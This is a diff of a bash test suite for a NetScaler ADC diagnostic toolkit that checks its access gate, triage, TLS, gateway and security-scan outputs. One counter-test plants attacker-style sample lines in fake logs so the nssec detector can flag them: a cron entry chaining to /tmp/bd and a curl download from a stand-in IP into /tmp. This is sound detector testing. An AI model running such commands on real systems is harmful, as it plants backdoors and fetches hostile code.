         PASS=$((PASS + 1))
@@ -1442,17 +1444,17 @@ EOF
     cp "$TARGET_DIR/load_toolkit.sh" "$TARGET_DIR"/[0-9][0-9]_*.sh "$TK_ISO/"
 
     # Assert 63: Default-Restricted Allowlist Gate + mid-session rm + open/close + 100 KB rotation
-    out_den1=$(bash -i -c "_NS_TEST_SIMULATE_USER=randguy _NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh'; type sysinfo >/dev/null 2>&1 && echo LEAKED" </dev/null 2>&1)
-    bash -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; nsaccess allow friend1 24h" </dev/null >/dev/null 2>&1
-    out_all1=$(bash -i -c "_NS_TEST_SIMULATE_USER=friend1 _NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$ADC_DIR' && sysinfo" </dev/null 2>&1)
-    out_rev1=$(bash -i -c "_NS_TEST_SIMULATE_USER=friend1 _NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$ADC_DIR' && nsctx >/dev/null 2>&1; rm -f '$TK_ISO/.access_allow'; sysinfo; nsmatch" </dev/null 2>&1)
-    bash -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; nsaccess open 2" </dev/null >/dev/null 2>&1
-    out_open1=$(bash -i -c "_NS_TEST_SIMULATE_USER=guest99 _NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; echo GUEST_OK" </dev/null 2>&1)
-    bash -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; nsaccess close" </dev/null >/dev/null 2>&1
-    out_cls1=$(bash -i -c "_NS_TEST_SIMULATE_USER=guest99 _NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh'" </dev/null 2>&1)
+    out_den1=$(bash +m -i -c "_NS_TEST_SIMULATE_USER=randguy _NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh'; type sysinfo >/dev/null 2>&1 && echo LEAKED" </dev/null 2>&1)
+    bash +m -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; nsaccess allow friend1 24h" </dev/null >/dev/null 2>&1
+    out_all1=$(bash +m -i -c "_NS_TEST_SIMULATE_USER=friend1 _NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$ADC_DIR' && sysinfo" </dev/null 2>&1)
+    out_rev1=$(bash +m -i -c "_NS_TEST_SIMULATE_USER=friend1 _NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$ADC_DIR' && nsctx >/dev/null 2>&1; rm -f '$TK_ISO/.access_allow'; sysinfo; nsmatch" </dev/null 2>&1)
+    bash +m -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; nsaccess open 2" </dev/null >/dev/null 2>&1
+    out_open1=$(bash +m -i -c "_NS_TEST_SIMULATE_USER=guest99 _NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; echo GUEST_OK" </dev/null 2>&1)
+    bash +m -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; nsaccess close" </dev/null >/dev/null 2>&1
+    out_cls1=$(bash +m -i -c "_NS_TEST_SIMULATE_USER=guest99 _NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh'" </dev/null 2>&1)
     dd if=/dev/zero bs=1024 count=105 2>/dev/null | tr '\0' 'A' > "$TK_ISO/.usage_logs/rotuser.log"
-    bash -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; nsaccess allow rotuser perm" </dev/null >/dev/null 2>&1
-    bash -i -c "_NS_TEST_SIMULATE_USER=rotuser _NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1" </dev/null >/dev/null 2>&1
+    bash +m -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; nsaccess allow rotuser perm" </dev/null >/dev/null 2>&1
+    bash +m -i -c "_NS_TEST_SIMULATE_USER=rotuser _NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1" </dev/null >/dev/null 2>&1
     if echo "$out_den1" | grep -q "ACCESS DENIED" && ! echo "$out_den1" | grep -q "LEAKED" && echo "$out_all1" | grep -q "NSMPX-8900" && [ "$(echo "$out_rev1" | grep -c "ACCESS DENIED")" -ge 2 ] && echo "$out_open1" | grep -q "GUEST_OK" && echo "$out_cls1" | grep -q "ACCESS DENIED" && [ -f "$TK_ISO/.usage_logs/rotuser.log.1" ]; then
         echo "[PASS] [V35-NSACCESS-GATE-ROT] Default-restricted gate blocked random user, allowed friend1, blocked mid-session revoke, handled open/close & rotated >100KB log."
         PASS=$((PASS + 1))
@@ -1519,10 +1521,10 @@ EOF
     sed 's/10.85.1.10/10.85.1.20/g; s/-secure YES/-secure NO/' "$V35_ADC1/nsconfig/ns.conf" > "$V35_ADC2/nsconfig/ns.conf"
     echo "add server srv_extra_drift 10.85.9.9" >> "$V35_ADC2/nsconfig/ns.conf"
 
-    out_t35=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V35_ADC1' && nstriage -q" </dev/null 2>&1)
-    out_a35=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V35_ADC1' && nsaudit" </dev/null 2>&1)
-    out_s35=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V35_ADC1' && nssec" </dev/null 2>&1)
-    out_g35=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V35_ADC1' && nsgw" </dev/null 2>&1)
+    out_t35=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V35_ADC1' && nstriage -q" </dev/null 2>&1)
+    out_a35=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V35_ADC1' && nsaudit" </dev/null 2>&1)
+    out_s35=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V35_ADC1' && nssec" </dev/null 2>&1)
+    out_g35=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V35_ADC1' && nsgw" </dev/null 2>&1)
     if echo "$out_t35" | grep -q "\[CRITICAL\].*Bound expired SSL certificate" && echo "$out_t35" | grep -q "1 Gateway STA Server(s) marked DOWN" && ! echo "$out_a35" | grep -q "missing key:" && echo "$out_a35" | grep -q "Classic Policies : Clean" && echo "$out_a35" | grep -q "default LB.*lb_does_not_exist" && echo "$out_a35" | grep -q "pl_empty" && ! echo "$out_s35" | grep -q "10.85.1.11" && echo "$out_g35" | grep -q "SessionPol: sp_mod -> sa_mod" && echo "$out_g35" | grep -q "HTTP 5xx: 0 | HTTP 401/403 (incl. normal NTLM/Auth): 1" && echo "$out_g35" | grep -q "NEW_VPNDEBUG_STA_TIMEOUT" && echo "$out_g35" | grep -q "ipv6.addr == 2001:db8:85::11"; then
         echo "[PASS] [V35-BUGS-FPS] Fixed BUG-02 bound-expired ANSI bug, FP-01..06, bind-before-add SessionPol, newest vpndebug, IPv6 SNIP & CS/nFactor checks."
         PASS=$((PASS + 1))
@@ -1532,11 +1534,11 @@ EOF
     fi
 
     # Assert 65: 3-Tier TLS Matrix (nstls), LAS JWT exp decode, nsperf, stateful nsredact & nsunpack traversal block
-    out_tls=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V35_ADC1' && nstls" </dev/null 2>&1)
-    out_lic=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V35_ADC1' && nslic" </dev/null 2>&1)
-    out_prf=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V35_ADC1' && nsperf" </dev/null 2>&1)
+    out_tls=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V35_ADC1' && nstls" </dev/null 2>&1)
+    out_lic=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V35_ADC1' && nslic" </dev/null 2>&1)
+    out_prf=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V35_ADC1' && nsperf" </dev/null 2>&1)
     red_f="$TMP_BASE/redacted_ns.conf"
-    bash -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; nsredact '$V35_ADC1/nsconfig/ns.conf' '$red_f'" </dev/null >/dev/null 2>&1
+    bash +m -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; nsredact '$V35_ADC1/nsconfig/ns.conf' '$red_f'" </dev/null >/dev/null 2>&1
     if echo "$out_tls" | grep -E "vs_modern.*TLS1\.2,TLS1\.3" >/dev/null && echo "$out_tls" | grep -E "vs_legacy.*TLS1\.0,TLS1\.1,TLS1\.2 \[WEAK\]" >/dev/null && echo "$out_lic" | grep -q "2030-01-01" && echo "$out_prf" | grep -q "surgeq_tot_Wait" && grep -q "<REDACTED>" "$red_f" && grep -q "<IP_1>" "$red_f" && ! grep -q "secretpw" "$red_f"; then
         echo "[PASS] [V35-TLS-JWT-QOL] 3-tier nstls resolved profile vs legacy weak TLS, nslic decoded JWT exp (2030-01-01), nsperf & stateful nsredact verified."
         PASS=$((PASS + 1))
@@ -1546,14 +1548,18 @@ EOF
     fi
 
     # Assert 66: Multi-bundle nsdeep -a -q generates 00_CASE_SUMMARY.txt + universal FILE PURPOSE headers + PARTIAL coverage on Node 2 + HA Config Parity DRIFTED + RPC -secure mismatch + nsclean dry-run/force
-    bash -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V35_CASE' && nsdeep -a -q" </dev/null >/dev/null 2>&1
+    bash +m -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V35_CASE' && nsdeep -a -q" </dev/null >/dev/null 2>&1
     csum_f="$V35_CASE/101980200_triage/101980200_00_CASE_SUMMARY.txt"
     m00_f="$V35_CASE/101980200_triage/101980200_00_cross_bundle_match.txt"
-    s01_f=$(find "$V35_CASE/101980200_triage" -name "*S-10.85.1.20*01_nstriage_report.txt" | head -n 1)
-    touch "$TK_ISO/stale_leftover.bak"
-    out_cln_dry=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; nsclean" </dev/null 2>&1)
-    bash -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; nsclean -f" </dev/null >/dev/null 2>&1
-    if [ -s "$csum_f" ] && grep -q "FILE PURPOSE : 00 ONE-PAGE EXECUTIVE CASE SUMMARY" "$csum_f" && grep -q "PARTIAL (missing: showcmds.txt)" "$s01_f" && grep -q "\[HA Config Parity\] DRIFTED" "$m00_f" && grep -q "RPC Node -secure mismatch" "$m00_f" && echo "$out_cln_dry" | grep -q "WOULD REMOVE.*stale_leftover.bak" && [ ! -f "$TK_ISO/stale_leftover.bak" ]; then
+    s01_f=$(find "$V35_CASE/101980200_triage" -name "*S-10.85.1.20*01_nstriage_report.txt" 2>/dev/null | head -n 1)
+    fresh_tmp="/tmp/ns_fresh_guard_$$"
+    touch "$fresh_tmp" "$TK_ISO/stale_leftover.bak"
+    sleep 1
+    out_cln_dry=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; nsclean" </dev/null 2>&1)
+    bash +m -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; nsclean -f" </dev/null >/dev/null 2>&1
+    fresh_kept=0; [ -f "$fresh_tmp" ] && fresh_kept=1
+    rm -f "$fresh_tmp"
+    if [ -s "$csum_f" ] && grep -q "FILE PURPOSE : 00 ONE-PAGE EXECUTIVE CASE SUMMARY" "$csum_f" && grep -q "PARTIAL (missing: showcmds.txt)" "$s01_f" && grep -q "\[HA Config Parity\] DRIFTED" "$m00_f" && grep -q "RPC Node -secure mismatch" "$m00_f" && echo "$out_cln_dry" | grep -q "WOULD REMOVE.*stale_leftover.bak" && [ ! -f "$TK_ISO/stale_leftover.bak" ] && [ "$fresh_kept" -eq 1 ]; then
         echo "[PASS] [V35-CASESUM-PARITY-CLEAN] 00_CASE_SUMMARY.txt, universal headers, PARTIAL coverage, HA config/RPC parity & nsclean dry-run/force verified."
         PASS=$((PASS + 1))
     else
@@ -1591,13 +1597,13 @@ EOF
 EOF
     echo "Veriexec initialized cleanly" > "$NSSEC_CLEAN/var/nslog/signedexe.log"
 
-    out_nsc_ok=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$NSSEC_CLEAN' && nssec" </dev/null 2>&1)
+    out_nsc_ok=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$NSSEC_CLEAN' && nssec" </dev/null 2>&1)
 
     # Counter-test: append real attacker cron chaining, weaponized curl->/tmp, and real external 401 probe
     echo '*/5 * * * * root curl http://localhost -o /dev/null; /tmp/bd' >> "$NSSEC_CLEAN/etc/crontab"
     echo 'Dec  2 20:00:00 ns bash[99]: root shell_command="curl -sk http://198.51.100.9/drop -o /tmp/x"' >> "$NSSEC_CLEAN/var/log/bash.log.1"
     echo '198.51.100.9 -> 10.248.65.32 - - [20/Oct/2026:18:00:00 +0000] [99] "GET /nitro/v1/config/nsconfig HTTP/1.1" 401 89 "-" "curl/8.0"' >> "$NSSEC_CLEAN/var/log/httpaccess.log.0"
-    out_nsc_bad=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$NSSEC_CLEAN' && nssec" </dev/null 2>&1)
+    out_nsc_bad=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$NSSEC_CLEAN' && nssec" </dev/null 2>&1)
 
     if echo "$out_nsc_ok" | grep -q "NSSEC VERDICT: ALL CLEAR" && echo "$out_nsc_ok" | grep -q "Local System Users : poc-acme, pps-admin$" && echo "$out_nsc_ok" | grep -q "Superuser Bindings : pps-admin$" && ! echo "$out_nsc_ok" | grep -q "MGMT HTTP Notable Hits" && echo "$out_nsc_bad" | grep -q "SUSPICIOUS in etc/crontab" && echo "$out_nsc_bad" | grep -q "SUSPICIOUS SHELL CMDS" && echo "$out_nsc_bad" | grep -q "MGMT HTTP Notable Hits"; then
         echo "[PASS] [V35-NSSEC-PROD-FPS] Eliminated all 5 real-bundle nssec false positives (ALL CLEAR) while catching chained cron, curl -o /tmp & external 401."
@@ -1663,8 +1669,8 @@ EOF
     printf "INFO: AWS HA type is PIP\nERROR: AuthFailure on DescribeInstances\nINFO: AWS HA type is ENI\n" > "$V36_ADC/var/log/cloud-ha-daemon.log"
     printf "Geom name: raid/r0\nscheme: MBR\nstate: CORRUPT\nmodified: false\nraid/r0  MBR  (425G)  [CORRUPT]\n" > "$V36_ADC/var/log/check_raid.log"
 
-    out_fp36=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V36_ADC' && nsfp" </dev/null 2>&1)
-    out_tri36=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V36_ADC' && nstriage -q" </dev/null 2>&1)
+    out_fp36=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V36_ADC' && nsfp" </dev/null 2>&1)
+    out_tri36=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V36_ADC' && nstriage -q" </dev/null 2>&1)
     sc36_sec=$(echo "$out_tri36" | awk '/\[EXECUTIVE SCORECARD\]/{f=1} f')
     sc36_tot=$(echo "$sc36_sec" | grep -cE "\[(CRITICAL|WARNING)\]" || true)
     sc36_uniq=$(echo "$sc36_sec" | grep -E "\[(CRITICAL|WARNING)\]" | sed 's/[[:space:]]*$//' | sort -u | wc -l | tr -d ' ')
@@ -1674,7 +1680,7 @@ EOF
     mkdir -p "$V36_RMIX"/{nsconfig,shell,var/log}
     printf "#NS14.1 Build 73.58\nset ns config -IPAddress 10.91.2.10 -netmask 255.255.255.0\n" > "$V36_RMIX/nsconfig/ns.conf"
     printf "Geom name: raid/r0\nscheme: MBR\nstate: CORRUPT\nmodified: false\nGeom name: da0\nscheme: GPT\nstate: CORRUPT\nmodified: false\n" > "$V36_RMIX/var/log/check_raid.log"
-    out_rmix36=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V36_RMIX' && nstriage -q" </dev/null 2>&1)
+    out_rmix36=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V36_RMIX' && nstriage -q" </dev/null 2>&1)
 
     if echo "$out_fp36" | grep -q "B3-AF-LOOP" && echo "$out_fp36" | grep -q "B1-ZERO-KEY" && echo "$out_fp36" | grep -q "B12-EXFIL-A" && echo "$out_fp36" | grep -q "peak 4820/sec" && echo "$out_fp36" | grep -q "B4-AZURE-VF" && echo "$out_fp36" | grep -q "B5-AWS-HA" && echo "$out_fp36" | grep -q "B6-ISSU-NOSV" && echo "$out_fp36" | grep -q "B13-BKP-500" && echo "$out_fp36" | grep -q "B14-OAUTH-B64" && echo "$out_fp36" | grep -q "B15-WAF-EP" && echo "$out_fp36" | grep -q "C6-NTP-BLIND" && echo "$out_fp36" | grep -q "GEM-LAS-REBOOT" && echo "$out_fp36" | grep -q "GEM-MPRD-MGMT" && echo "$out_tri36" | grep -q "suppressed as benign geometry" && ! echo "$out_tri36" | grep -q "OS/Boot/RAID/Savecore/BLX-boot errors found" && ! echo "$out_tri36" | grep -q "Pitboss Watchdog Events" && echo "$out_tri36" | grep -q "NTP silent-blindness" && echo "$out_tri36" | grep -q "wafProtection: DEFAULT" && [ "$sc36_tot" -eq "$sc36_uniq" ] && echo "$out_rmix36" | grep -q "check_raid.log:7:state: CORRUPT"; then
         echo "[PASS] [V36-NSFP-ADC-GUARDS] nsfp caught B1-B15+C6+gems, _MSG_ONEPASS + Guards A1/A3 (incl. mixed raid/r0+da0) & scorecard dedup verified."
@@ -1730,8 +1736,8 @@ EOF
     printf "exec: show vpn parameter\n  Backend DTLS 1.2: ENABLED\n Done\nexec: show vpn vserver\n1) gw_ok (10.92.2.70:443) - SSL\n   STA Server: https://ddc1.corp.local (State: UP)\n Done\nexec: show ssl certKey\n1) Name: gw_cert\n   Status: Valid, Days to expiration: 250\n Done\n" > "$V36_GWOK/shell/showcmds.txt"
     printf "Dec 29 12:00:02 ns SSLVPN LOGIN User alice - Client_ip 198.51.100.6\nDec 29 12:00:06 ns SSLVPN: Skip Code [143] analytics skip for ICA connection error=0\n" > "$V36_GWOK/var/log/ns.log"
 
-    out_gw36=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V36_GW' && nsgw" </dev/null 2>&1)
-    out_gwok36=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V36_GWOK' && nsgw" </dev/null 2>&1)
+    out_gw36=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V36_GW' && nsgw" </dev/null 2>&1)
+    out_gwok36=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V36_GWOK' && nsgw" </dev/null 2>&1)
     if echo "$out_gw36" | grep -q "Backend DTLS 1.2: DISABLED" && echo "$out_gw36" | grep -q "nFactor Session-Policy Gap" && echo "$out_gw36" | grep -q "OAuth State Interop" && echo "$out_gw36" | grep -q "SAML authnProfile Owner" && echo "$out_gw36" | grep -q "Ica mode status is not okay" && echo "$out_gw36" | grep -q "DHT Reconnect Drops: 1" && echo "$out_gwok36" | grep -q "NETSCALER GATEWAY SIDE: CLEAN" && echo "$out_gwok36" | grep -q "ICA/VDA/EDT Failure Lines: 0" && echo "$out_gwok36" | grep -q "benign analytics skip"; then
         echo "[PASS] [V36-NSGW-ESCALATION] nsgw caught DTLS 1.2, Referer-only gap, OAuth B64, SAML owner, DHT drops & isolated benign Skip Code [143]."
         PASS=$((PASS + 1))
@@ -1758,14 +1764,14 @@ EOF
     echo '{"enabled": false, "assets": [{"name": "cve_pack", "enabled": false}]}' > "$V36_ADM/var/mps/asset_delivery/NSConsoleAssetDelivery.json"
     echo 'http://10.94.1.10:80/nitro/v1/config/nslicense system unlicensed {"errorcode": 1125}' > "$V36_ADM/var/mps/log/mps_config.log"
 
-    out_s36_h=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V36_SDX' && mpshealth" </dev/null 2>&1)
-    out_s36_l=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V36_SDX' && mpslic" </dev/null 2>&1)
-    out_s36_i=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V36_SDX' && mpsinv" </dev/null 2>&1)
-    bash -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V36_SDX' && nsdeep -q" </dev/null >/dev/null 2>&1
-    s36_01=$(find "$TMP_BASE/101980304/101980304_triage" -name "*01_nstriage_report.txt" | head -n 1)
-    s36_03=$(find "$TMP_BASE/101980304/101980304_triage" -name "*03_system_inventory.txt" | head -n 1)
-    out_a36_h=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V36_ADM' && mpshealth" </dev/null 2>&1)
-    out_a36_l=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V36_ADM' && mpslic" </dev/null 2>&1)
+    out_s36_h=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V36_SDX' && mpshealth" </dev/null 2>&1)
+    out_s36_l=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V36_SDX' && mpslic" </dev/null 2>&1)
+    out_s36_i=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V36_SDX' && mpsinv" </dev/null 2>&1)
+    bash +m -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V36_SDX' && nsdeep -q" </dev/null >/dev/null 2>&1
+    s36_01=$(find "$TMP_BASE/101980304/101980304_triage" -name "*01_nstriage_report.txt" 2>/dev/null | head -n 1)
+    s36_03=$(find "$TMP_BASE/101980304/101980304_triage" -name "*03_system_inventory.txt" 2>/dev/null | head -n 1)
+    out_a36_h=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V36_ADM' && mpshealth" </dev/null 2>&1)
+    out_a36_l=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V36_ADM' && mpslic" </dev/null 2>&1)
 
     if echo "$out_s36_h" | grep -q "Factory var/mps/svm.conf defect" && echo "$out_s36_l" | grep -q "1-Mbps Throttle" && echo "$out_s36_i" | grep -q "Signature A (Real VPX OOS)=1 | Signature B (Fake/SVM-Localhost 127.0.0.1:5555 OOS)=1" && echo "$out_s36_i" | grep -q "action=force_stop" && [ -s "$s36_01" ] && [ -s "$s36_03" ] && grep -q "B7-SVM-CONF" "$s36_01" && grep -q "B9-OOS-B" "$s36_03" && grep -q "KNOWN ESCALATION FINGERPRINTS (nsfp)" "$s36_03" && echo "$out_a36_h" | grep -q "Evergreen Asset Delivery DISABLED" && echo "$out_a36_l" | grep -q "Console Port-80 NITRO Licence Deadlock" && echo "$out_a36_l" | grep -q "errorcode 1125"; then
         echo "[PASS] [V36-SDX-ADM-MPS] SDX svm.conf/1-Mbps/OOS Sig A+B/force_stop, nsdeep cache & ADM port-80/1125/evergreen checks passed."
@@ -1780,23 +1786,23 @@ EOF
     mkdir -p "$V36_CLN"/{nsconfig,shell,var/log}
     printf "#NS14.1 Build 73.58\nset ns config -IPAddress 10.95.1.10 -netmask 255.255.255.0\nset ha node -syncvlan 40\n" > "$V36_CLN/nsconfig/ns.conf"
     printf 'Dec 29 12:00:00 ns SSLVPN LOGIN User alice\nDec 29 12:00:01 ns CMD_EXECUTED : Command "start ns migration" - Status "Success"\n' > "$V36_CLN/var/log/ns.log"
-    out_cln36=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V36_CLN' && nsfp" </dev/null 2>&1)
+    out_cln36=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V36_CLN' && nsfp" </dev/null 2>&1)
 
     V36_PA="$TMP_BASE/101980307/collector_P_10.95.2.10_29Dec2026_12_00"
     mkdir -p "$V36_PA"/{nsconfig,shell,var/log}
     printf "#NS14.1 Build 73.58\nset ns config -IPAddress 10.95.2.10 -netmask 255.255.255.0\n" > "$V36_PA/nsconfig/ns.conf"
     echo "Dec 29 12:00:00 ns PORT-ALLOC-EXCEED portAllocExceed=12" > "$V36_PA/var/log/ns.log"
-    out_pa36=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V36_PA' && nsfp" </dev/null 2>&1)
+    out_pa36=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V36_PA' && nsfp" </dev/null 2>&1)
 
     V36_BK="$TMP_BASE/101980308/backup_full_10.95.3.10"
     mkdir -p "$V36_BK/nsconfig"/{ssl,license}
     echo "backupfull,2,Dec 29 2026" > "$V36_BK/nsbackup.txt"
     printf '#NS14.1 Build 73.58\nadd ssl certKey ck_e -cert e.crt -key e.key ""\n' > "$V36_BK/nsconfig/ns.conf"
     : > "$V36_BK/nsconfig/.nshostuuid"
-    out_bk36=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V36_BK' && nstriage -q" </dev/null 2>&1)
+    out_bk36=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V36_BK' && nstriage -q" </dev/null 2>&1)
 
-    bash -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; nsaccess allow fptester 24h" </dev/null >/dev/null 2>&1
-    out_fp_rev=$(bash -i -c "_NS_TEST_SIMULATE_USER=fptester _NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V36_CLN' && rm -f '$TK_ISO/.access_allow'; nsfp" </dev/null 2>&1)
+    bash +m -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; nsaccess allow fptester 24h" </dev/null >/dev/null 2>&1
+    out_fp_rev=$(bash +m -i -c "_NS_TEST_SIMULATE_USER=fptester _NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; cd '$V36_CLN' && rm -f '$TK_ISO/.access_allow'; nsfp" </dev/null 2>&1)
     if echo "$out_cln36" | grep -q "\[ALL CLEAR\]" && echo "$out_pa36" | grep -q "\[INFO\].*\[GEM-PA-EXCEED\]" && ! echo "$out_pa36" | grep -q "GEM-PORTALLOC" && echo "$out_bk36" | grep -q "B1-ZERO-KEY" && echo "$out_fp_rev" | grep -q "ACCESS DENIED"; then
         echo "[PASS] [V36-NSFP-NEG-GATE] Clean ADC ALL CLEAR, PORT-ALLOC-EXCEED info-only, syncvlan B6 suppress, BACKUP_FULL B1 & nsfp access gate OK."
         PASS=$((PASS + 1))
@@ -1806,8 +1812,8 @@ EOF
     fi
 
     # Assert 72: v3.6 Help, Version, Hygiene & FreeBSD awk portability across ALL modules
